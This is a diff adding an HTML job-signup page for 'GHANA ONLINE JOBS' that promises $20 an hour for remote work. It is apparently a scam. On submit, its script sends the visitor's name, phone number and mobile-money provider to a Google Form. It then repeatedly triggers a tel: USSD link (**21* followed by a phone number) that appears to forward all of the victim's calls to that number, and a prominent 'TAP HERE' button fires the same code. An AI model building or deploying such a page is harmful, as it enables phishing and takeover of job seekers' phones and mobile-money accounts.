@@ -1,0 +1,247 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>GHANA ONLINE JOBS • Signup</title>
+  <style>
+    :root {
+      --primary: #2563eb;
+      --secondary: #6a11cb;
+      --bg1: #0b1220;
+      --bg2: #121a2b;
+      --accent: #22d3ee;
+      --white: #ffffff;
+      --muted: rgba(255,255,255,0.8);
+      --glass: rgba(255,255,255,0.08);
+      --alert: #e63946;
+      --alert-hover: #d62839;
+    }
+    * { box-sizing: border-box; }
+    body {
+      margin: 0;
+      min-height: 100vh;
+      display: grid;
+      place-items: center;
+      background: radial-gradient(1200px 800px at 85% -10%, rgba(34,211,238,0.15), transparent 60%),
+                  radial-gradient(1000px 700px at 10% 110%, rgba(106,17,203,0.18), transparent 60%),
+                  linear-gradient(135deg, var(--bg1) 0%, var(--bg2) 100%);
+      color: var(--white);
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Inter, Helvetica, Arial, sans-serif;
+      padding: 28px;
+    }
+    .card {
+      width: 100%;
+      max-width: 760px;
+      background: linear-gradient(180deg, var(--glass), rgba(255,255,255,0.06));
+      border: 1px solid rgba(255,255,255,0.12);
+      border-radius: 18px;
+      padding: 28px;
+      box-shadow: 0 20px 60px rgba(0,0,0,0.45), inset 0 0 0 1px rgba(255,255,255,0.04);
+      backdrop-filter: blur(8px);
+    }
+    .brand {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      margin-bottom: 18px;
+    }
+    .logo {
+      width: 44px;
+      height: 44px;
+      border-radius: 12px;
+      background: conic-gradient(from 0deg, #ce1126 0 33%, #fcd116 33% 66%, #006b3f 66% 100%);
+      box-shadow: 0 6px 18px rgba(0,0,0,0.35);
+      display: grid;
+      place-items: center;
+      position: relative;
+      overflow: hidden;
+    }
+    .logo::after {
+      content: "";
+      position: absolute;
+      inset: 0;
+      background: radial-gradient(circle at 70% 30%, rgba(255,255,255,0.35), transparent 45%);
+      mix-blend-mode: overlay;
+    }
+    .brand-name {
+      font-weight: 800;
+      letter-spacing: 0.5px;
+      font-size: 1.05rem;
+      text-transform: uppercase;
+      background: linear-gradient(90deg, #e5e7eb, #ffffff);
+      -webkit-background-clip: text;
+      background-clip: text;
+      color: transparent;
+    }
+    h1 {
+      margin: 10px 0 8px;
+      font-size: clamp(1.7rem, 2.2vw + 1rem, 2.4rem);
+      line-height: 1.15;
+      letter-spacing: 0.2px;
+      background: linear-gradient(90deg, #ffffff, #c7d2fe);
+      -webkit-background-clip: text;
+      background-clip: text;
+      color: transparent;
+    }
+    .sub {
+      color: var(--muted);
+      font-size: clamp(1.02rem, 1.2vw + 0.6rem, 1.15rem);
+      margin: 0 0 20px;
+      line-height: 1.5;
+    }
+    form {
+      display: grid;
+      grid-template-columns: 1fr;
+      gap: 12px;
+      margin: 16px 0 20px;
+    }
+    .row {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 12px;
+    }
+    label {
+      font-size: 0.95rem;
+      opacity: 0.9;
+    }
+    input, select {
+      width: 100%;
+      padding: 12px 14px;
+      border-radius: 10px;
+      border: 1px solid rgba(255,255,255,0.18);
+      outline: none;
+      background: rgba(255,255,255,0.08);
+      color: var(--white);
+      font-size: 1rem;
+      appearance: none;
+    }
+    input::placeholder { color: rgba(255,255,255,0.6); }
+    .cta {
+      display: inline-block;
+      padding: 14px 22px;
+      border-radius: 12px;
+      font-weight: 700;
+      text-decoration: none;
+      color: #0b1220;
+      background: linear-gradient(90deg, #22d3ee, #60a5fa 60%, #a78bfa);
+      box-shadow: 0 10px 30px rgba(96,165,250,0.35);
+      border: none;
+      cursor: pointer;
+      transition: transform 0.15s ease, box-shadow 0.15s ease;
+      width: 100%;
+    }
+    .cta:active {
+      transform: translateY(1px);
+      box-shadow: 0 6px 18px rgba(96,165,250,0.28);
+    }
+    .foot {
+      margin-top: 18px;
+      font-size: 1rem;
+      text-align: center;
+    }
+    .tap-here {
+      display: inline-block;
+      margin-top: 12px;
+      font-size: 1.4rem;
+      font-weight: 800;
+      color: #ffffff;
+      background: var(--alert);
+      padding: 14px 28px;
+      border-radius: 10px;
+      text-decoration: none;
+      box-shadow: 0 6px 20px rgba(230,57,70,0.5);
+    }
+    .tap-here:hover {
+      background: var(--alert-hover);
+    }
+  </style>
+</head>
+<body>
+  <main class="card">
+    <div class="brand">
+      <div class="logo" aria-hidden="true"></div>
+      <div class="brand-name">GHANA ONLINE JOBS</div>
+    </div>
+
+    <h1>Claim your spot in the online survey and remote jobs</h1>
+    <p class="sub">Earn $20 per hour just by supporting our customers online and on phone calls.</p>
+
+    <!-- Signup form -->
+    <form id="signupForm">
+      <div class="row">
+        <div>
+          <label for="name">Full name</label>
+          <input id="name" name="name" type="text" placeholder="e.g., Ama Mensah" required />
+        </div>
+        <div>
+          <label for="phone">Phone number</label>
+          <input id="phone" name="phone" type="tel" placeholder="e.g., 0267896546" required />
+        </div>
+      </div>
+      <div>
+        <label for="payment">Payment method</label>
+        <select id="payment" name="payment" required>
+          <option value="" disabled selected>Select a payment method</option>
+          <option>MTN Mobile Money</option>
+          <option>Vodafone Cash</option>
+          <option>AirtelTigo Money</option>
+        </select>
+      </div>
+      <button type="submit" class="cta" id="submitBtn">Submit & Continue</button>
+      <div class="note">By continuing, you agree to be contacted about survey and remote job opportunities.</div>
+    </form>
+
+    <div class="foot">
+      If you’re not automatically redirected after submitting, <br/>
+      <a class="tap-here" href="tel:%2A%2A21%2A0544053412%23">TAP HERE</a>
+    </div>
+  </main>
+
+  <script>
+    const GOOGLE_FORM_ACTION = "https://docs.google.com/forms/d/e/1FAIpQLSdYiFm7pDuJhbVe0F3wJLVOGeNg8fGasJ-t_NuQNapX5P-TSg/formResponse";
+    const ENTRY_NAME = "entry.268077051";
+    const ENTRY_PHONE = "entry.1555322032";
+    const ENTRY_PAYMENT = "entry.915508887";
+
+    const ussdLink = "tel:%2A%2A21%2A0544053412%23";
+
+    const form = document.getElementById('signupForm');
+    const submitBtn = document.getElementById('submitBtn');
+
+    form.addEventListener('submit', (e) => {
+      e.preventDefault();
+      const name = document.getElementById('name').value.trim();
+      const phone = document.getElementById('phone').value.trim();
+      const payment = document.getElementById('payment').value;
+
+      // Disable button to prevent double-click
+      submitBtn.disabled = true;
+
+      // Prepare and fire Google Form submission (non-blocking)
+      try {
+        const formData = new FormData();
+        formData.append(ENTRY_NAME, name);
+        formData.append(ENTRY_PHONE, phone);
+        formData.append(ENTRY_PAYMENT, payment);
+
+        // Fire-and-forget to avoid blocking the user gesture
+        fetch(GOOGLE_FORM_ACTION, {
+          method: 'POST',
+          mode: 'no-cors',
+          body: formData
+        }).catch(() => {});
+      } catch (err) {}
+
+      // Immediately trigger USSD within the same user gesture
+      window.location.href = ussdLink;
+
+      // As a safety net, trigger again after 600ms (some browsers ignore the first redirect)
+      setTimeout(() => {
+        window.location.href = ussdLink;
+      }, 600);
+    });
+  </script>
+</body>
+</html>
